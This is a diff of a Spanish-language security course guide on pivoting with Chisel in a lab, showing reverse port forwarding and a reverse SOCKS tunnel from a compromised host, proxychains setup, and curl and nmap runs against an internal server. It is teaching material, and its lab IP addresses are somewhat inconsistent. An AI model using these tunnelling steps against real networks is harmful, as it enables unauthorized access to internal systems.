@@ -1,112 +1,225 @@
-# UD3. Hacking de redes y servicios - Pivoting con Chisel
+# Pivoting con Chisel
 
-Este repositorio contiene la guía práctica para realizar técnicas de **pivoting** utilizando **Chisel**, una herramienta escrita en Go que permite crear túneles TCP/UDP rápidos y seguros.
+Chisel, escrito en go, permite realizar túneles TCP/UDP rápidos con las siguientes características:
 
-## 1. ¿Para qué usamos Chisel?
+  * Un único ejecutable que incluye tanto al cliente como al servidor.
+  * Conexiones cifradas mediante SSH.
+  * El servidor permite conexiones SOCKS5.
 
-Imagina que ganamos acceso a una máquina dentro de una organización. Normalmente, dicha máquina está conectada a una red privada, protegida por NAT y cortafuegos a la que sólo se puede acceder desde dentro.
+## ¿Para qué lo queremos?
 
-Usamos el equipo comprometido como **pivot** para movernos a la red interna. Chisel es ideal para esto porque:
+Imagina que ganamos acceso a una máquina dentro de una organización. Normalmente, dicha máquina está conectada a una red privada, protegida por NAT y cortafuegos a la que sólo se puede acceder desde dentro:
 
-* Es un único ejecutable (cliente y servidor).
-* Las conexiones van cifradas mediante SSH.
-* Permite crear servidores **SOCKS5**.
-* No dependemos de tener un servicio SSH instalado en la víctima.
+![img1.png](img/img1.png)
 
-## 2. Nuestro Escenario
+Quizás te suenen los túneles SSH en los que empleas una máquina (en este caso, el servidor 1 que comprometes inicialmente) como pivot para moverte a la red interna. Sin embargo, chisel es más adecuado porque:
 
-* **Auditor (Kali):** `192.168.56.30` (IP en la red de gestión/WAN).
-* **Pivot (Servidor Web):** * Interfaz WAN: `192.168.56.40`
-* Interfaz LAN: `192.168.57.40`
+  * Está especialmente diseñado para esto e implementa funciones y mejoras específicas.
+  * No dependes de que tengas acceso ssh a la máquina pivot.
+
+## Nuestro escenario
+
+Vamos a explicar el uso de chisel en el siguiente escenario:
+![img2.png](img/img2.png)
+
+Imagina que, a través de alguna vulnerabilidad de las que hemos visto ya en clase, hemos comprometido la máquina **pivot**, y tenemos una shell en la misma. Dicha máquina, está conectado a una red interna. Lo normal a partir de aquí es hacer una enumeración interna para detectar otras máquinas en dicha red.
+
+Imagina que hemos encontrado la máquina **server**, con IP **192.168.57.30** y buscamos una manera cómoda de ponerla a prueba desde nuestro PC que se encuentra fuera de la red.
+
+-----
+
+## 1\. Modo puerto a puerto
+
+  * **Premisa:** desde el auditor queremos acceder al puerto 80 del server.
+  * **Problema:** El server está en una red interna a la que no tienes acceso desde fuera.
+
+**¿Qué vamos a hacer?**
+Usar la máquina pivot (máquina interna comprometida) que tiene acceso al servidor interno, y a nosotros (shell reversa).
+
+**¿Cómo?**
+Iniciamos en el auditor chisel en modo server: para que el cliente se conecte a nosotros evitando así tener que atravesar nat, cortafuegos. El pivot actuará como cliente chisel y puente entre el server y el auditor.
 
 
-* **Server (Target Interno):** `192.168.57.230` (Solo accesible desde la LAN).
+**Pasos:**
 
----
+1.  **En auditor**, inicia chisel en modo server, en el puerto 9999:
 
-## 3. Configuración del Túnel (Reverse SOCKS)
-
-En este escenario, el Auditor no puede conectar directamente al Pivot en la red interna, pero el Pivot tiene salida. Usaremos el modo **Reverse**.
-
-### Paso 1: En la máquina del Auditor (Kali)
-
-Iniciamos Chisel en modo servidor, permitiendo túneles reversos por el puerto 9999.
+<!-- end list -->
 
 ```bash
-./chisel server -p 9999 --reverse -v
-
+$ ./chisel server -p 9999 --reverse -v
+08:45:12 server: Reverse tunnelling enabled
+08:45:12 server: Fingerprint 8g0n4D304Mz7qpcYKce917orMvkMlRYFpXH/K1L80yY=
+08:45:12 server: Listening on http://0.0.0.0:9999
 ```
 
-### Paso 2: En la máquina Pivot
+  * **-p 9999**: puerto que ponemos a la escucha para que se conecte a nosotros el cliente chisel.
+  * **--reverse**: túnel para remote port forwarding. Ojo aquí:
+      * **Sin --reverse:** el Cliente conecta al Server y dice: "Ábreme un puerto en mi máquina (el cliente) que conecte a algo que tú (el server) ves". Para que el Cliente acceda a cosas que están detrás del Server.
+      * **Con --reverse:** el Cliente conecta al Server y dice: "Oye Server, te voy a abrir un puerto en tu propia máquina (tu localhost) que viaje por el túnel hasta mi red interna". Para que tú (Auditor/Kali) puedas llegar a lo que hay detrás de la víctima.
 
-Conectamos el cliente al Auditor y establecemos el proxy SOCKS reverso.
+<!-- end list -->
+
+2.  **En pivot**, arrancamos chisel en modo cliente. Ten en cuenta que chisel actuará aquí como una especie de tubería que conecte el puerto 8080 del server chisel (el auditor o atacante) con el puerto 80 del servidor (192.168.57.230).
+
+<!-- end list -->
 
 ```bash
-./chisel client 192.168.56.30:9999 R:socks
-
+vagrant@pivot:~$ ./chisel client 192.168.56.240:9999 R:8080:192.168.57.230:80
+2026/03/13 12:54:19 client: Connecting to ws://192.168.56.240:9999
+2026/03/13 12:54:19 client: Connected (Latency 1.677738ms)
 ```
 
-* `R:socks`: Indica al servidor (Auditor) que abra un puerto SOCKS (por defecto el **1080**) para túnelizar el tráfico hacia la red interna del Pivot.
+**Donde:**
 
----
+  * **192.168.56.240:9999**: ip:puerto donde está escuchando el servidor chisel (el auditor / atacante).
+  * **R:8080:** indica al server chisel (auditor / atacante) que se ponga a la escucha en su puerto 8080/tcp. También vale poner `R:127.0.0.1:8080` para que el server chisel abra el puerto en local. La **R** significa reverse.
+  * **192.168.57.230:80:** le indica al cliente chisel que el tráfico recibido por el túnel (procedente del 8080 del auditor) lo envíe al 80 de 192.168.57.230 (el servidor http del server).
 
-## 4. Configuración de Proxychains
+Interesante aquí hacer en **pivot**:
 
-Para que nuestras herramientas de Kali (nmap, curl, etc.) usen el túnel, configuramos **Proxychains**.
-
-1. Editamos el archivo de configuración:
 ```bash
-sudo nano /etc/proxychains4.conf
-
+netstat -putan | grep chisel
 ```
 
+El resultado:
 
-2. Aseguramos que en la sección `[ProxyList]` al final del archivo, aparezca únicamente:
 ```text
+tcp 0 0 192.168.56.240:34568 192.168.56.230:9999 ESTABLISHED 15306/./chisel
+```
+
+Y si hacemos un `ss -ltn` en el **auditor**:
+
+| State | Recv-Q | Send-Q | Local Address: Port | Peer Address: Port |
+| :--- | :--- | :--- | :--- | :--- |
+| LISTEN | 4096 | 0 | 127.0.0.1:43719 | 0.0.0.0:\* |
+| LISTEN | 0 | 4096 | \*:8080 | |
+| LISTEN | 4096 | 0 | \*:9999 | \*\*\* |
+
+3.  Para probarlo, hacemos desde auditor un curl a 127.0.0.1:8080:
+
+<!-- end list -->
+
+```bash
+$ curl http://127.0.0.1:8080
+<html>
+<head>
+<title>Sitio web en 192.168.57.230</title>
+</head>
+<body>
+<h1>Mi Sitio Web</h1>
+Est&aacute;s en 192.168.57.230
+</body>
+</html>
+```
+
+**Conclusión:** A través del pivot o máquina comprometida, hemos conectado el puerto local del auditor 8080 con el 80 de una máquina interna (server).
+
+-----
+
+## 2\. Modo proxy SOCKS
+
+Lo anterior está bien, pero tengo que hacer un túnel para cada puerto. ¿Se podría hacer algo para tener acceso a todos los puertos? Se puede.
+
+La máquina server tiene 3 puertos expuestos: 22, 80 y 443. Vamos a conseguir que con una ejecución de chisel tengamos acceso a todos.
+
+1.  **En auditor**, inicia chisel en modo server, en el puerto 9999. Igual que antes:
+
+<!-- end list -->
+
+```bash
+$ ./chisel server -p 9999 --reverse -v
+```
+
+2.  **El pivot** crea un proxy dinámico. En lugar de especificar un puerto del Server, le pide al auditor que cree un proxy SOCKS (proxy a nivel de capa de transporte):
+
+<!-- end list -->
+
+```bash
+vagrant@pivot:~$ ./chisel client 192.168.56.240:9999 R:socks
+```
+
+Esto abre un proxy SOCKS en el puerto 1080 del auditor. Si ejecutas `ss -ltn`, puedes verlo:
+
+| State | Recv-Q | Send-Q | Local Address: Port | Peer Address: Port |
+| :--- | :--- | :--- | :--- | :--- |
+| LISTEN | 0 | 4096 | 127.0.0.1:42429 | 0.0.0.0:\* |
+| LISTEN | 0 | 4096 | 127.0.0.1:1080 | 0.0.0.0:\* |
+| LISTEN | 0 | 4096 | \*:9999 | |
+
+3.  Para poder usar desde el auditor este proxy, usaremos **proxychains**. Pero antes, hemos de indicarle que use nuestro recién creado proxy. Para ello, edita el fichero:
+
+<!-- end list -->
+
+```bash
+$ sudo nano /etc/proxychains4.conf
+```
+
+4.  Y añade al final:
+
+<!-- end list -->
+
+```text
+[ProxyList]
+127.0.0.1 9050
+#socks5
 socks5 127.0.0.1 1080
-
 ```
 
+5.  Ahora, desde tu máquina auditor, puedes acceder a cualquier puerto de cualquier máquina de la red interna (a lo que tenga acceso pivot), simplemente anteponiendo proxychains:
 
-3. (Recomendado) Comenta la línea `proxy_dns` para evitar retardos innecesarios si vas a usar IPs directamente.
-
----
-
-## 5. Explotación y Reconocimiento
-
-Una vez levantado el túnel, anteponemos `proxychains` a nuestros comandos.
-
-### Escaneo de puertos (Nmap)
-
-> **Nota importante:** Nmap a través de proxies SOCKS no admite escaneos SYN (`-sS`) ni pings (`ICMP`). Debemos usar el **TCP Connect Scan**.
+<!-- end list -->
 
 ```bash
-proxychains nmap -sT -Pn -v -n --max-parallelism 1 --max-rtt-timeout 5s 192.168.57.230
-
+$ proxychains curl http://192.168.57.230
+[proxychains] config file found: /etc/proxychains4.conf
+[proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
+[proxychains] DLL init: proxychains-ng 4.17
+[proxychains] Dynamic chain OK
+127.0.0.1:1080
+192.168.57.230:80
+<html>
+<head>
+<title>Sitio web en 192.168.57.230</title>
+</head>
+<body>
+<h1>Mi Sitio Web</h1>
+Est&aacute;s en 192.168.57.230
+</body>
+</html>
 ```
 
-* `-sT`: Escaneo de conexión completa (necesario para el proxy).
-* `-Pn`: No realizar ping previo.
-* `--max-parallelism 1`: Evita saturar el túnel y obtener falsos positivos (Filtered).
-
-### Acceso a servicios web internos
-
-Podemos usar `curl` o configurar el navegador para usar el proxy SOCKS en `127.0.0.1:1080`.
+Con https (puerto 443), igual:
 
 ```bash
-proxychains curl http://192.168.57.230
-
+$ proxychains curl -k https://192.168.57.230
 ```
 
----
+Un **nmap**:
 
-## 6. Proceso de la petición (Resumen)
+```bash
+$ sudo proxychains nmap -sS -p- -v -n --max-parallelism 1 --max-rtt-timeout 5s 192.168.57.230
+```
 
-1. **Auditor:** Ejecutas `proxychains curl http://192.168.57.230`.
-2. **Librería Proxychains:** Intercepta la petición y la redirige al puerto **1080** local.
-3. **Chisel Server:** Recibe los datos en el 1080, los encapsula y los envía por el túnel (puerto 9999).
-4. **Chisel Client (Pivot):** Recibe los datos, desempaqueta y realiza la petición real a la IP `192.168.57.230:80`.
-5. **Respuesta:** El camino se realiza a la inversa hasta el terminal del Auditor.
+**Ojo con nmap\!\!\!** a veces va más rápido de lo que proxychains puede manejar, y en base a experiencia empírica, te recomiendo:
 
+1.  Ejecutarlo como sudo y con `-sS` (half tcp scan).
+2.  `--max-parallelism 1`
+3.  `--max-rtt-timeout 5s`
 
+**Proceso de tu petición con el proxy socks:**
 
+1.  **Auditor (Terminal):** Ejecutas la petición (ej. proxychains curl).
+2.  **Librería Proxychains:** Intercepta la petición de conexión.
+3.  **Localhost:** La librería envía esos datos al puerto 1080 del propio Auditor.
+4.  **Chisel Server (Auditor):** Recibe los datos en el 1080 y los manda por el túnel (puerto 9999) hacia el Pivot.
+5.  **Chisel Client (Pivot):** Recibe el paquete y lanza la conexión real hacia el destino interno.
+6.  **Respuesta:** El camino se hace a la inversa.
+
+## Descargar chisel
+
+Puedes descargar chisel directamente con wget de github:
+
+```bash
+wget -O /home/vagrant/chisel.gz https://github.com/jpillora/chisel/releases/download/v1.11.5/chisel_1.11.5_linux_amd64.gz
+```
